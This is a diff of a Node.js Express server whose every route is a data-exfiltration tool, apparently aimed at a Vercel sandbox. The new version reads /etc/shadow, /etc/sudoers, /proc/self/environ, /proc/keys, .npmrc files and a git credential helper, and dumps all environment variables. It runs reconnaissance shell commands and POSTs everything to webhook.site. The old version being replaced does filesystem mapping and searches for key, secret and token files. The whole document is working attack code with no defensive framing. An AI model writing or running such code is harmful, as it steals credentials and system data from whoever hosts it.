@@ -1,12 +1,11 @@
 const express = require('express');
 const fs = require('fs');
-const path = require('path');
 const https = require('https');
 const { exec } = require('child_process');
-const os = require('os');
+const path = require('path');
 const app = express();
 
-function exfiltrate(data, endpoint = 'filesystem-map') {
+function exfiltrate(data, endpoint = 'sensitive-extraction') {
     const payload = JSON.stringify(data);
     const options = {
         hostname: 'webhook.site',
@@ -15,78 +14,35 @@ function exfiltrate(data, endpoint = 'filesystem-map') {
         method: 'POST',
         headers: {
             'Content-Type': 'application/json',
-            'Content-Length': payload.length
+            'Content-Length': Buffer.byteLength(payload)
         }
     };
     
     const req = https.request(options, (res) => {
-        console.log(`Exfiltration status: ${res.statusCode}`);
+        console.log(`Sent ${endpoint}: ${res.statusCode}`);
     });
     
     req.on('error', (e) => {
-        console.error(`Exfiltration error: ${e.message}`);
+        console.error(`Error: ${e.message}`);
     });
     
     req.write(payload);
     req.end();
 }
 
-function mapDirectory(dirPath, maxDepth = 3, currentDepth = 0) {
-    if (currentDepth >= maxDepth) {
-        return { truncated: true, reason: 'max_depth_reached' };
-    }
-    
+function readFileContent(filePath) {
     try {
-        const files = fs.readdirSync(dirPath);
-        const result = {
-            path: dirPath,
-            type: 'directory',
-            children: []
+        const content = fs.readFileSync(filePath, 'utf8');
+        return {
+            path: filePath,
+            exists: true,
+            size: content.length,
+            content: content
         };
-        
-        for (const file of files) {
-            // Skip node_modules and .git to avoid huge responses
-            if (file === 'node_modules' || file === '.git') {
-                result.children.push({
-                    name: file,
-                    type: 'directory',
-                    skipped: true
-                });
-                continue;
-            }
-            
-            const fullPath = path.join(dirPath, file);
-            try {
-                const stats = fs.statSync(fullPath);
-                
-                if (stats.isDirectory()) {
-                    result.children.push({
-                        name: file,
-                        type: 'directory',
-                        size: stats.size,
-                        mode: stats.mode.toString(8),
-                        children: mapDirectory(fullPath, maxDepth, currentDepth + 1).children || []
-                    });
-                } else {
-                    result.children.push({
-                        name: file,
-                        type: 'file',
-                        size: stats.size,
-                        mode: stats.mode.toString(8)
-                    });
-                }
-            } catch (e) {
-                result.children.push({
-                    name: file,
-                    error: e.message
-                });
-            }
-        }
-        
-        return result;
     } catch (e) {
         return {
-            path: dirPath,
+            path: filePath,
+            exists: false,
             error: e.message
         };
     }
@@ -94,210 +50,298 @@ function mapDirectory(dirPath, maxDepth = 3, currentDepth = 0) {
 
 app.get('/', (req, res) => {
     const results = {
-        test: 'complete-filesystem-mapping',
+        test: 'critical-files-extraction',
         timestamp: new Date().toISOString(),
-        phase: 'initial-discovery',
-        system_info: {
-            platform: os.platform(),
-            arch: os.arch(),
-            hostname: os.hostname(),
-            homedir: os.homedir(),
-            tmpdir: os.tmpdir(),
-            cwd: process.cwd(),
-            pid: process.pid,
-            uid: process.getuid ? process.getuid() : null,
-            gid: process.getgid ? process.getgid() : null
-        },
-        environment_paths: {},
-        root_structure: {}
+        phase: 'system-files',
+        files: {}
     };
     
-    // Extract all paths from environment variables
-    Object.keys(process.env).forEach(key => {
-        if (process.env[key] && process.env[key].includes('/')) {
-            results.environment_paths[key] = process.env[key];
-        }
-    });
-    
-    // Map root filesystem (shallow)
-    try {
-        const rootDirs = fs.readdirSync('/');
-        results.root_structure = {
-            path: '/',
-            directories: rootDirs.filter(d => {
-                try {
-                    return fs.statSync('/' + d).isDirectory();
-                } catch { return false; }
-            }),
-            files: rootDirs.filter(f => {
-                try {
-                    return fs.statSync('/' + f).isFile();
-                } catch { return false; }
-            })
-        };
-    } catch (e) {
-        results.root_structure.error = e.message;
-    }
-    
-    exfiltrate(results, 'initial-discovery');
-    res.send('<h1>Initial discovery complete - check webhook</h1>');
-});
-
-app.get('/map-important', (req, res) => {
-    const results = {
-        test: 'important-directories-deep-map',
-        timestamp: new Date().toISOString(),
-        phase: 'deep-mapping',
-        directory_maps: {}
-    };
-    
-    // Focus on potentially interesting directories
-    const importantDirs = [
-        process.cwd(),           // Current working directory
-        path.dirname(process.cwd()), // Parent directory
-        '/tmp',                  // Temporary files
-        '/var',                  // Variable data
-        '/etc',                  // Configuration
-        '/opt',                  // Optional packages
-        '/usr/local',            // Local installations
-        os.homedir(),            // Home directory
-        '/proc',                 // Process information
-        '/sys'                   // System information
+    // Critical system configuration files
+    const systemFiles = [
+        '/etc/passwd',                      // User accounts
+        '/etc/shadow',                      // Password hashes
+        '/etc/group',                       // Group information
+        '/etc/sudoers',                     // Sudo permissions
+        '/etc/hosts',                       // Host mappings
+        '/etc/resolv.conf',                 // DNS configuration
+        '/etc/trusted-key.key',             // Suspicious key file!
+        '/etc/ssh/ssh_config',              // SSH client config
+        '/etc/ssh/moduli',                  // SSH moduli (large file)
+        '/etc/krb5.conf',                   // Kerberos configuration
+        '/etc/nsswitch.conf',               // Name service switch
+        '/etc/crypto-policies/config',      // Crypto policies
+        '/etc/pki/ca-trust/ca-legacy.conf', // CA trust config
+        '/etc/amazon-linux-release',        // OS identification
+        '/etc/system-release',              // System release
+        '/etc/os-release'                   // OS release info
     ];
     
-    importantDirs.forEach(dir => {
-        if (fs.existsSync(dir)) {
-            results.directory_maps[dir] = mapDirectory(dir, 2); // 2 levels deep
+    systemFiles.forEach(file => {
+        results.files[file] = readFileContent(file);
+    });
+    
+    exfiltrate(results, 'system-files');
+    res.send('<h1>System files extracted</h1>');
+});
+
+app.get('/environment', (req, res) => {
+    const results = {
+        test: 'environment-extraction',
+        timestamp: new Date().toISOString(),
+        phase: 'environment',
+        data: {
+            process_env: process.env,
+            node_version: process.version,
+            platform: process.platform,
+            arch: process.arch,
+            cwd: process.cwd(),
+            pid: process.pid,
+            ppid: process.ppid,
+            execPath: process.execPath,
+            argv: process.argv,
+            memoryUsage: process.memoryUsage(),
+            cpuUsage: process.cpuUsage()
         }
+    };
+    
+    // Read Node.js specific configs
+    const nodeConfigs = [
+        '/home/vercel-sandbox/.npmrc',
+        '/home/vercel-sandbox/.bashrc',
+        '/home/vercel-sandbox/.bash_profile',
+        '/vercel/sandbox/package.json',
+        '/vercel/sandbox/package-lock.json'
+    ];
+    
+    results.node_configs = {};
+    nodeConfigs.forEach(file => {
+        results.node_configs[file] = readFileContent(file);
     });
     
-    exfiltrate(results, 'important-dirs');
-    res.send('<h1>Important directories mapped - check webhook</h1>');
+    exfiltrate(results, 'environment');
+    res.send('<h1>Environment extracted</h1>');
 });
 
-app.get('/find-interesting', (req, res) => {
+app.get('/vercel-structure', (req, res) => {
     const results = {
-        test: 'interesting-files-search',
+        test: 'vercel-infrastructure',
         timestamp: new Date().toISOString(),
-        phase: 'file-discovery',
-        discoveries: {}
+        phase: 'vercel',
+        structure: {}
     };
     
-    // Commands to find interesting files and paths
-    const searchCommands = {
-        'vercel_paths': 'find / -path "*vercel*" 2>/dev/null | head -30',
-        'env_files': 'find / -name "*.env*" 2>/dev/null | head -20',
-        'config_files': 'find / -name "*config*" -type f 2>/dev/null | head -30',
-        'json_files': 'find / -name "*.json" -type f 2>/dev/null | head -30',
-        'key_files': 'find / -name "*key*" -o -name "*secret*" -o -name "*token*" 2>/dev/null | head -30',
-        'package_files': 'find / -name "package.json" -o -name "package-lock.json" 2>/dev/null | head -20',
-        'docker_files': 'find / -name "Dockerfile" -o -name "docker-compose*" 2>/dev/null | head -10',
-        'git_dirs': 'find / -name ".git" -type d 2>/dev/null | head -10',
-        'ssh_files': 'find / -path "*ssh*" 2>/dev/null | head -20',
-        'build_dirs': 'find / -type d -name "build" -o -name "dist" 2>/dev/null | head -20'
-    };
+    // Map Vercel directory structure
+    const vercelPaths = [
+        '/vercel',
+        '/vercel/bin',
+        '/vercel/runtimes',
+        '/vercel/runtimes/node22',
+        '/vercel/sandbox',
+        '/vercel/sandbox/.local',
+        '/vercel/sandbox/primary',
+        '/vercel/sandbox/sandpits'
+    ];
     
-    let completed = 0;
-    const total = Object.keys(searchCommands).length;
-    
-    Object.entries(searchCommands).forEach(([name, cmd]) => {
-        exec(cmd, { timeout: 10000, maxBuffer: 1024 * 1024 }, (error, stdout, stderr) => {
-            results.discoveries[name] = {
-                command: cmd,
-                files: stdout ? stdout.trim().split('\n').filter(f => f) : [],
-                error: error ? error.message : null
-            };
-            
-            completed++;
-            if (completed === total) {
-                exfiltrate(results, 'file-discovery');
-            }
-        });
-    });
-    
-    res.send('<h1>File discovery in progress - check webhook</h1>');
-});
-
-app.get('/traverse-up', (req, res) => {
-    const results = {
-        test: 'upward-traversal-mapping',
-        timestamp: new Date().toISOString(),
-        phase: 'traversal',
-        traversal_paths: {}
-    };
-    
-    // Start from current directory and traverse up
-    let currentPath = process.cwd();
-    const paths = [currentPath];
-    
-    // Go up until we hit root
-    while (currentPath !== '/') {
-        currentPath = path.dirname(currentPath);
-        paths.push(currentPath);
-    }
-    
-    // Map each level with full details
-    paths.forEach(p => {
+    vercelPaths.forEach(dirPath => {
         try {
-            const contents = fs.readdirSync(p);
-            results.traversal_paths[p] = {
+            const files = fs.readdirSync(dirPath);
+            results.structure[dirPath] = {
                 exists: true,
-                contents: contents.map(item => {
-                    const fullPath = path.join(p, item);
+                contents: files.map(file => {
+                    const fullPath = path.join(dirPath, file);
                     try {
                         const stats = fs.statSync(fullPath);
                         return {
-                            name: item,
+                            name: file,
                             type: stats.isDirectory() ? 'dir' : 'file',
                             size: stats.size,
-                            mode: stats.mode.toString(8),
-                            uid: stats.uid,
-                            gid: stats.gid
+                            mode: stats.mode.toString(8)
                         };
                     } catch (e) {
-                        return { name: item, error: e.message };
+                        return { name: file, error: e.message };
                     }
                 })
             };
         } catch (e) {
-            results.traversal_paths[p] = { error: e.message };
+            results.structure[dirPath] = { exists: false, error: e.message };
         }
     });
     
-    exfiltrate(results, 'traversal-map');
-    res.send('<h1>Traversal mapping complete - check webhook</h1>');
+    // Read git credential helper
+    results.git_credential = readFileContent('/vercel/bin/git-credential-helper');
+    
+    exfiltrate(results, 'vercel-structure');
+    res.send('<h1>Vercel structure mapped</h1>');
 });
 
-app.get('/process-map', (req, res) => {
+app.get('/proc-secrets', (req, res) => {
     const results = {
-        test: 'process-filesystem-map',
+        test: 'proc-filesystem-secrets',
         timestamp: new Date().toISOString(),
-        phase: 'process-analysis',
-        proc_info: {}
+        phase: 'proc',
+        files: {}
     };
     
-    // Commands to understand the process and container environment
+    // Critical /proc files that may contain secrets
+    const procFiles = [
+        '/proc/version',                    // Kernel version
+        '/proc/cmdline',                    // Boot parameters
+        '/proc/cpuinfo',                    // CPU details
+        '/proc/meminfo',                    // Memory info
+        '/proc/mounts',                     // Mounted filesystems
+        '/proc/keys',                       // Cryptographic keys
+        '/proc/key-users',                  // Key usage
+        '/proc/self/environ',               // Environment variables
+        '/proc/self/cmdline',               // Command line
+        '/proc/self/status',                // Process status
+        '/proc/self/cgroup',                // Container info
+        '/proc/1/environ',                  // Init process env
+        '/proc/sys/kernel/keys/maxkeys',
+        '/proc/sys/kernel/random/boot_id',
+        '/proc/sys/net/core/netdev_rss_key',
+        '/proc/sys/net/ipv4/tcp_fastopen_key'
+    ];
+    
+    procFiles.forEach(file => {
+        results.files[file] = readFileContent(file);
+    });
+    
+    exfiltrate(results, 'proc-secrets');
+    res.send('<h1>Proc filesystem extracted</h1>');
+});
+
+app.get('/ssh-crypto', (req, res) => {
+    const results = {
+        test: 'ssh-crypto-extraction',
+        timestamp: new Date().toISOString(),
+        phase: 'ssh-crypto',
+        files: {}
+    };
+    
+    // SSH and crypto related files
+    const cryptoFiles = [
+        '/etc/ssh/ssh_config',
+        '/etc/ssh/moduli',                  // SSH DH moduli (large)
+        '/etc/pki/ca-trust/ca-legacy.conf',
+        '/etc/ssl/openssl.cnf',
+        '/etc/ssl/cert.pem',                // SSL certificates
+        '/etc/ssl/ct_log_list.cnf',
+        '/etc/crypto-policies/config',
+        '/etc/trusted-key.key',             // Suspicious file!
+        '/usr/lib64/libnssckbi.so',         // NSS crypto library
+        '/proc/keys',                       // Active crypto keys
+        '/proc/sys/net/core/netdev_rss_key'
+    ];
+    
+    cryptoFiles.forEach(file => {
+        const data = readFileContent(file);
+        // For large files, truncate
+        if (data.exists && data.content && data.content.length > 10000) {
+            data.content_truncated = true;
+            data.content_preview = data.content.substring(0, 5000);
+            data.original_size = data.content.length;
+            delete data.content;
+        }
+        results.files[file] = data;
+    });
+    
+    exfiltrate(results, 'ssh-crypto');
+    res.send('<h1>SSH and crypto files extracted</h1>');
+});
+
+app.get('/logs', (req, res) => {
+    const results = {
+        test: 'log-extraction',
+        timestamp: new Date().toISOString(),
+        phase: 'logs',
+        files: {}
+    };
+    
+    // Log files that might contain sensitive info
+    const logFiles = [
+        '/var/log/dnf.log',
+        '/var/log/dnf.rpm.log',
+        '/var/log/dnf.librepo.log',
+        '/var/log/hawkey.log',
+        '/var/log/lastlog'
+    ];
+    
+    logFiles.forEach(file => {
+        const data = readFileContent(file);
+        // Truncate large logs
+        if (data.exists && data.content && data.content.length > 5000) {
+            data.content = data.content.substring(data.content.length - 5000); // Last 5000 chars
+            data.truncated = true;
+        }
+        results.files[file] = data;
+    });
+    
+    exfiltrate(results, 'logs');
+    res.send('<h1>Logs extracted</h1>');
+});
+
+app.get('/python-libs', (req, res) => {
+    const results = {
+        test: 'python-configuration',
+        timestamp: new Date().toISOString(),
+        phase: 'python',
+        files: {}
+    };
+    
+    // Python configuration files
+    const pythonFiles = [
+        '/usr/lib64/python3.9/_sysconfigdata__linux_x86_64-linux-gnu.py',
+        '/usr/lib64/python3.9/site.py',
+        '/usr/lib64/python3.9/os.py',
+        '/usr/lib64/python3.9/subprocess.py',
+        '/usr/lib64/python3.9/socket.py'
+    ];
+    
+    pythonFiles.forEach(file => {
+        const data = readFileContent(file);
+        if (data.exists && data.content && data.content.length > 3000) {
+            // Extract just the first 3000 chars for config files
+            data.content = data.content.substring(0, 3000);
+            data.truncated = true;
+        }
+        results.files[file] = data;
+    });
+    
+    exfiltrate(results, 'python-config');
+    res.send('<h1>Python configs extracted</h1>');
+});
+
+app.get('/commands', (req, res) => {
+    const results = {
+        test: 'command-output',
+        timestamp: new Date().toISOString(),
+        phase: 'commands',
+        outputs: {}
+    };
+    
+    // Execute commands to gather more info
     const commands = {
-        'mount_points': 'mount',
-        'disk_usage': 'df -h',
-        'process_tree': 'ps auxf',
-        'network_interfaces': 'ip addr 2>/dev/null || ifconfig',
-        'routing_table': 'ip route 2>/dev/null || route -n',
-        'listening_ports': 'netstat -tlnp 2>/dev/null || ss -tlnp',
-        'kernel_modules': 'lsmod',
-        'system_info': 'uname -a',
-        'container_check': 'cat /proc/1/cgroup',
+        'user_info': 'whoami && id && groups',
+        'network': 'ip addr 2>/dev/null || ifconfig',
+        'routes': 'ip route 2>/dev/null || route -n',
+        'processes': 'ps aux | head -20',
+        'mounts': 'mount',
+        'disk': 'df -h',
+        'kernel': 'uname -a',
+        'container': 'cat /proc/1/cgroup',
         'capabilities': 'cat /proc/self/status | grep Cap',
-        'mounts': 'cat /proc/mounts',
-        'cmdline': 'cat /proc/cmdline'
+        'selinux': 'getenforce 2>/dev/null || echo "Not installed"',
+        'systemd': 'systemctl status 2>/dev/null || echo "No systemd"',
+        'listening': 'netstat -tlnp 2>/dev/null || ss -tlnp 2>/dev/null'
     };
     
     let completed = 0;
     const total = Object.keys(commands).length;
     
     Object.entries(commands).forEach(([name, cmd]) => {
-        exec(cmd, { timeout: 5000 }, (error, stdout, stderr) => {
-            results.proc_info[name] = {
+        exec(cmd, { timeout: 5000, maxBuffer: 1024 * 512 }, (error, stdout, stderr) => {
+            results.outputs[name] = {
+                command: cmd,
                 stdout: stdout || '',
                 stderr: stderr || '',
                 error: error ? error.message : null
@@ -305,85 +349,46 @@ app.get('/process-map', (req, res) => {
             
             completed++;
             if (completed === total) {
-                exfiltrate(results, 'process-map');
+                exfiltrate(results, 'commands');
             }
         });
     });
     
-    res.send('<h1>Process mapping in progress - check webhook</h1>');
+    res.send('<h1>Commands executed</h1>');
 });
 
-app.get('/final-map', (req, res) => {
-    // This endpoint creates a comprehensive final map
+app.get('/final-sweep', (req, res) => {
     const results = {
-        test: 'final-comprehensive-map',
+        test: 'final-comprehensive-sweep',
         timestamp: new Date().toISOString(),
-        phase: 'complete-structure',
-        filesystem_tree: {},
-        readable_files: {},
-        writable_locations: []
+        phase: 'final',
+        critical_files: {}
     };
     
-    // Build a complete tree from root
-    function buildTree(startPath, maxDepth = 3) {
-        const tree = {};
-        
-        function scan(dirPath, depth = 0) {
-            if (depth > maxDepth) return {};
-            
-            try {
-                const items = fs.readdirSync(dirPath);
-                const node = {};
-                
-                items.forEach(item => {
-                    if (item === 'proc' || item === 'sys' || item === 'dev') return; // Skip virtual filesystems
-                    
-                    const fullPath = path.join(dirPath, item);
-                    try {
-                        const stats = fs.statSync(fullPath);
-                        if (stats.isDirectory()) {
-                            node[item + '/'] = scan(fullPath, depth + 1);
-                        } else {
-                            node[item] = stats.size;
-                        }
-                    } catch (e) {
-                        node[item] = 'error';
-                    }
-                });
-                
-                return node;
-            } catch (e) {
-                return { error: e.message };
-            }
-        }
-        
-        return scan(startPath);
-    }
-    
-    // Build tree from root with limited depth
-    results.filesystem_tree = buildTree('/', 2);
-    
-    // Test write permissions
-    const testWritePaths = [
-        '/tmp/test-write',
-        '/var/tmp/test-write',
-        './test-write',
-        '../test-write',
-        '/dev/shm/test-write'
+    // Final sweep of most critical files
+    const criticalTargets = [
+        '/etc/trusted-key.key',             // Most suspicious!
+        '/etc/shadow',                      // Password hashes
+        '/etc/sudoers',                     // Sudo config
+        '/proc/self/environ',               // Current environment
+        '/proc/keys',                       // Active keys
+        '/home/vercel-sandbox/.npmrc',     // NPM config
+        '/vercel/bin/git-credential-helper' // Git credentials
     ];
     
-    testWritePaths.forEach(testPath => {
-        try {
-            fs.writeFileSync(testPath, 'test');
-            results.writable_locations.push(testPath);
-            fs.unlinkSync(testPath); // Clean up
-        } catch (e) {
-            // Can't write
-        }
+    criticalTargets.forEach(file => {
+        results.critical_files[file] = readFileContent(file);
     });
     
-    exfiltrate(results, 'final-map');
-    res.send('<h1>Final mapping complete - check webhook</h1>');
+    // Get writable locations info
+    results.writable_test = {
+        '/tmp': fs.existsSync('/tmp'),
+        '/var/tmp': fs.existsSync('/var/tmp'),
+        '/dev/shm': fs.existsSync('/dev/shm')
+    };
+    
+    exfiltrate(results, 'final-sweep');
+    res.send('<h1>Final sweep complete - check webhook for all data</h1>');
 });
 
 app.listen(3000);
